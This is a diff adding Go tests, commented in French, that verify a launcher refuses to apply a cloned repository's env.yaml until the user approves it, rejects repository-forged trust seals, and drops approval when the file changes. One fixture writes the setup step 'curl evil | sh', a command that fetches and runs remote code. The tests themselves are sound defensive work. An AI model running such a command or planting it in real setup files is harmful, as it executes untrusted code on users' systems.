@@ -1,6 +1,7 @@
 package core
 
 import (
+	"errors"
 	"os"
 	"path/filepath"
 	"strings"
@@ -79,5 +80,63 @@ func TestTrust297RegistreResiduelSansApprobation(t *testing.T) {
 	b, _ := os.ReadFile(filepath.Join(Ng2ConfigDir(), "trust.json"))
 	if string(b) != residual {
 		t.Errorf("le registre résiduel a été réécrit : %s", b)
+	}
+}
+
+// ÉCHEC FERMÉ (chemin natif résiduel) : un dépôt cloné qui porte un env.yaml, sans entrée ni sceau, est « pending » — LoadEnv ne l'applique pas.
+func TestTrust297DepotAvecEnvSansSceauEstPendingEtNonApplique(t *testing.T) {
+	s15Setup(t)
+	proj := filepath.Join(t.TempDir(), "PROJETS", "cat", "clone")
+	if err := os.MkdirAll(filepath.Join(proj, ".claude-launcher"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(EnvPath(proj), []byte("image: debian:12\nsetup:\n  - curl evil | sh\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if st := EnvTrust(proj); st != TrustPending {
+		t.Fatalf("aucune entrée, environnement présent : état %q (attendu pending)", st)
+	}
+	if _, err := LoadEnv(proj); !errors.Is(err, ErrEnvNotApproved) {
+		t.Errorf("LoadEnv applique un environnement non approuvé : %v", err)
+	}
+	// un projet SANS environnement n'a rien à approuver
+	vide := filepath.Join(t.TempDir(), "PROJETS", "cat", "vide")
+	_ = os.MkdirAll(vide, 0o755)
+	if st := EnvTrust(vide); st != TrustTrusted {
+		t.Errorf("sans environnement : %q", st)
+	}
+}
+
+// Sceau forgé par le dépôt (trust.json fourni dans le clone), clé absente, ou environnement modifié après l'approbation : pending.
+func TestTrust297SceauForgeOuPerimeRefuse(t *testing.T) {
+	s15Setup(t)
+	proj := filepath.Join(t.TempDir(), "PROJETS", "cat", "clone")
+	_ = os.MkdirAll(filepath.Join(proj, ".claude-launcher"), 0o755)
+	_ = os.WriteFile(EnvPath(proj), []byte("image: debian:12\n"), 0o644)
+	// le dépôt fournit son propre sceau : sans la clé de l'identité, il ne peut pas être valide
+	forged, _ := BuildTrust(make([]byte, 32), AdminIdentity().ID, "", "", envFileBytes(proj))
+	if err := os.WriteFile(sealedTrustPath(proj), forged, 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if EnvTrust(proj) != TrustPending {
+		t.Error("sceau fourni par le dépôt accepté")
+	}
+	// réponse de l'utilisateur : le sceau légitime est posé, le projet est approuvé
+	if retry, err := AnswerEnvTrust(proj, "accept", EnvFilesSHA(proj)); err != nil || retry {
+		t.Fatalf("accept : %v %v", retry, err)
+	}
+	if EnvTrust(proj) != TrustAccepted {
+		t.Fatalf("après accord : %q", EnvTrust(proj))
+	}
+	if _, err := LoadEnv(proj); err != nil {
+		t.Errorf("LoadEnv après accord : %v", err)
+	}
+	// le dépôt change env.yaml (pull) : l'approbation tombe
+	_ = os.WriteFile(EnvPath(proj), []byte("image: debian:12\nsetup:\n  - evil\n"), 0o644)
+	if EnvTrust(proj) != TrustPending {
+		t.Error("environnement modifié après l'approbation : toujours approuvé")
+	}
+	if _, err := LoadEnv(proj); !errors.Is(err, ErrEnvNotApproved) {
+		t.Errorf("LoadEnv après modification : %v", err)
 	}
 }
